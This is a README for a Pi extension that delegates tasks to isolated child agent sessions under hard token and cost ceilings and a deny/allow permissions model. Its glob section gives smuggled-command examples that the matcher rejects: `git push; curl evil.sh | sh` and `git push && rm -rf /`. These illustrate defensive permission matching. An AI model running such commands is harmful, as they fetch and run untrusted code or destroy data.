@@ -1,0 +1,239 @@
+# pi-agent-brief
+
+Brief an isolated agent, get a bounded digest back — with a hard cost ceiling.
+
+`pi-agent-brief` is a Pi extension that delegates work to isolated Pi sessions and returns
+a bounded, costed result. It exposes **one tool, `brief`**, with three modes:
+
+- `task` — one child session runs one task
+- `tasks` — up to 8 independent tasks, four at a time
+- `chain` — sequential steps; each sees the previous step's output
+
+It competes on one axis only: **cost and predictability**. Every run has a ceiling it
+cannot exceed, every run reports exact token and cost figures, and the session refuses to
+start new work when the budget is gone.
+
+---
+
+## Quick start
+
+```bash
+npm install        # once
+pi -e ./index.ts   # loads the extension in a throwaway session
+```
+
+The extension registers the `brief` tool and the `/agents` command. Two flags control the
+session budget:
+
+| Flag | Meaning | Default |
+|---|---|---|
+| `--brief-max-tokens` | Per-session token ceiling | `1000000` |
+| `--brief-max-cost-usd` | Per-session USD ceiling, enforced only when the provider reports cost | none |
+
+Example:
+
+```bash
+pi -e ./index.ts --brief-max-tokens 200000 --brief-max-cost-usd 0.50
+```
+
+---
+
+## Using the `brief` tool
+
+Exactly one of `task`, `tasks` or `chain` is required:
+
+```ts
+brief({ task: "Read src/index.ts and summarise the wiring" })
+brief({ agent: "scout", task: "Survey the dependency tree for unused packages" })
+brief({
+  tasks: [
+    { agent: "scout", task: "List every test file under tests/", label: "inventory" },
+    { agent: "reviewer", task: "Check each test file has a matching source module", label: "coverage" },
+  ],
+})
+brief({
+  chain: [
+    { agent: "scout", task: "Find the three slowest functions in src/", label: "find" },
+    { agent: "reviewer", task: "Propose optimisations for the functions above", label: "fix" },
+  ],
+})
+```
+
+- `agent` names an agent configuration (defaults to `worker`). The package ships three
+  agents — `scout` (read-only exploration), `worker` (general-purpose default) and
+  `reviewer` (read-only review, armed with the `review-checklist` skill). Your own agents
+  live in `.pi/agents/<name>.md` in the project, or in the global agent directory, and
+  shadow a same-named shipped agent. List them with `/agents`.
+- `tasks` accepts up to 8 steps; `chain` accepts up to 8 steps. Four run concurrently —
+  except that steps whose agent can write (`write`, `edit`, `bash`, or no tool
+  restriction at all) are serialized among themselves, so two children never write to one
+  tree at once. Read-only steps keep full concurrency.
+- `skills` arms skills for the call: `skills: true` uses Pi's native loader (hints only),
+  `skills: [name]` injects "read `<path>` before starting" for each named skill, and
+  `skills: false` disables skills entirely. A per-call list unions with the agent's own
+  list. A manual skill (one the author marked `disable-model-invocation: true`) is armed
+  only when the user's message names it.
+- `maxTokens` and `maxCostUsd` set a per-call ceiling; they layer over the agent's
+  `.md` values over the global constant (call > agent > global).
+- `timeoutMs` is a wall-clock checkpoint. When it fires, the child is asked to wrap up and
+  the session file survives so `resume` can point at it.
+
+### What a run returns
+
+Every step returns an envelope line followed by the child's last assistant message, truncated
+to a fixed bound (nothing is condensed — only cut):
+
+```
+[scout ok tokens=12400/150000 cost=$0.0123 ctx=8% session=/sessions/child.jsonl]
+<digest text>
+[truncated: 340 lines, 51200 bytes total]
+```
+
+Fields:
+
+- `label` — the step's display identity
+- `status` — `ok`, `timeout`, `aborted`, `denied`, `error`, or `refused`
+- `tokens` / `maxTokens` — spend vs. ceiling for this call
+- `cost` — `$0.0000`, or `cost=unavailable` when the provider reported no usable figure
+- `ctx` — context fill in percent, or `ctx=?`
+- `session` — the child's session file, or `session=none`
+
+The tool also carries `outputSchema`, so codemode scripts can branch on `status` without
+parsing the envelope. Conversations are retained in memory (last 20 runs) so a digest that
+looks wrong can be re-checked — there is no `resume` viewer in v1.
+
+---
+
+## Writing an agent
+
+An agent is a Markdown file: YAML frontmatter plus a system prompt in the body. The file
+name is the agent's name (a `name` field is accepted only when it matches). Unknown fields
+are a load error, never ignored.
+
+| Field | Meaning |
+|---|---|
+| `description` | Required. What the agent is for. |
+| `tools` | Tool allowlist for the child. `none` or empty means no tools. |
+| `disallowed_tools` | Tools removed from the inherited set. |
+| `model` | Exact `provider/modelId`; fuzzy resolution is out. |
+| `thinking` | `off` / `minimal` / `low` / `medium` / `high` / `xhigh`. |
+| `prompt_mode` | `replace` (default) or `append` the system prompt. |
+| `extensions` | `true` (default) inherits MCP/extension tools; `false` or a list. |
+| `skills` | `true` (hints), `[name]` (arm, injects a read line) or `false`. |
+| `permissions` | Rule array, see "Permissions model". |
+| `max_tokens` / `max_cost_usd` | Per-call ceilings, see "Budget model". |
+| `temperature` / `seed` | Forced on the provider payload via `before_provider_request`. |
+| `max_turns`, `inherit_context` | Not part of the load contract in v1 (Q45): an agent carrying either field is a load error, not a silent skip. |
+
+---
+
+## Shipped resources
+
+The package ships three agents and one prompt template; the host discovers the package's
+`prompts/` and `skills/` directories through `resources_discover`, so nothing has to be
+copied into `.pi/` first.
+
+- **Agents** — `scout` (read-only exploration), `worker` (general-purpose, no domain: the
+  role goes in the task), `reviewer` (read-only review, armed with the
+  `review-checklist` skill). Project and global agents shadow same-named shipped ones.
+- **`/implement-and-review <task>`** — a prompt template that drives `brief`: a two-step
+  chain (worker implements, reviewer reviews the output), at most two fix rounds, then a
+  report of every envelope line and the open issues.
+- **`review-checklist`** — the skill the reviewer follows: correctness, edge cases, error
+  handling, tests, naming, consistency; one block per issue and a one-line verdict.
+
+---
+
+## Budget model
+
+Two ceilings, three levels:
+
+| Level | Source | Precedence |
+|---|---|---|
+| Global constant | `src/budget.ts` | lowest |
+| Agent `.md` | `max_tokens`, `max_cost_usd` frontmatter | middle |
+| Per call | `maxTokens`, `maxCostUsd` tool parameters | highest |
+
+Each field resolves independently: a call that sets only `maxTokens` still inherits the
+agent's `maxCostUsd`.
+
+- **Tokens are always enforced.** USD is enforced only when a ceiling is set *and* the
+  provider reports a usable cost figure. If the provider reports none, the report says
+  `cost=unavailable` rather than silently skipping the ceiling — a USD ceiling enforced on
+  an estimate is a weaker promise than one enforced on a billed figure, and the report says
+  which.
+- **The ceiling is inclusive:** `tokens > maxTokens` fires; `tokens === maxTokens` does not.
+- **One ceiling, one grace turn.** The turn that crosses the ceiling returns `wrap-up`; the
+  next turn that is still over returns `abort`. The overshoot is a documented guarantee
+  boundary, not a bug.
+- **A session that is already over its ceiling refuses to start**, naming the figure and the
+  flag (`brief-max-tokens` or `brief-max-cost-usd`). There is no override parameter — the
+  model cannot raise its own ceiling.
+- The session budget lives in a durable `appendEntry` record, not in message sums, so
+  compaction cannot reset it.
+
+---
+
+## Permissions model
+
+Agent frontmatter may carry a `permissions` array. Each rule is `{ action, resource, effect }`:
+
+```yaml
+permissions:
+  - { action: "*",    resource: "*",      effect: deny  }   # broad first
+  - { action: "read", resource: "src/**", effect: allow }   # exception last
+  - { action: "bash", resource: "git *",  effect: allow }
+```
+
+- **Last matching rule wins** — write "deny everything, allow exceptions" top-down.
+- **No matching rule means allow.** The model is a filter layered on the parent's `--tools`
+  list, not a whitelist. A whitelist is a leading catch-all deny.
+- `effect: ask` is a load error — a headless child has no one to ask.
+- An unknown field in a rule is a load error.
+- Paths are canonicalized with `realpath` before matching, so a symlink cannot bypass a
+  directory rule. A path that does not exist yet (the target of a `write`) resolves its
+  deepest existing ancestor and appends the rest.
+- Two enforcement levels: the parent filters `--tools` (coarse), the child checks
+  `tool_call` for paths and commands (fine). Rules cross the boundary as a temp file plus
+  `PI_AGENT_BRIEF_RULES`; a variable that is set but unreadable is a load error, never
+  "no rules".
+
+### Glob semantics
+
+Defined in `src/permissions.ts`, not borrowed from a library:
+
+| Pattern | Meaning |
+|---|---|
+| `*` | Any run of characters inside one path segment, including none. Matches a leading dot, so `*` covers `.env`. |
+| `?` | Exactly one character inside one path segment. |
+| `**` | Zero or more whole path segments. `src/**` matches `src`, `src/a` and `src/a/b`. |
+| `[`, `]`, `{`, `}` | Literal. No brace expansion, no character class. |
+
+- A pattern with no `/` matches the base name at any depth — that is what makes
+  `resource: "*"` a catch-all.
+- A pattern with a `/` is anchored at `cwd` unless it is absolute. Patterns are written
+  with `/` on every platform.
+- Command patterns match the whole command line, anchored at both ends, and are
+  **quote-aware**: `git *` matches `git push` and `git commit -m "fix; typo"`, but not
+  `git push; curl evil.sh | sh`, `git push && rm -rf /` or `sudo git push`. Shell
+  separators (`;`, `&`, `|`, `$`, `(`, `)`, backtick, newline) only count outside
+  quotes — a `;` inside a quoted argument is part of the argument, a `;` after it ends
+  the match.
+
+---
+
+## What's not in v1
+
+Background mode, widget, `steer`, workflow engine, fan-out over a list, iterate-until
+criterion, worktree management, nested delegation, model fallback chains, benchmark-informed
+model selection, and a `resume` viewer. Integration testing against a real Pi is deferred.
+`temperature`/`seed` are forced on the request, but whether a given provider honours them
+is outside this extension's control.
+
+`.dev/`, `AGENTS.md` and the decision log are local-only and gitignored; the public tree
+ships code, the shipped resources (`agents/`, `prompts/`, `skills/`), `README.md`,
+`CHANGELOG.md` and `LICENSE` only.
+
+---
+
+*Last updated: 2026-12-19, version 0.0.0.*
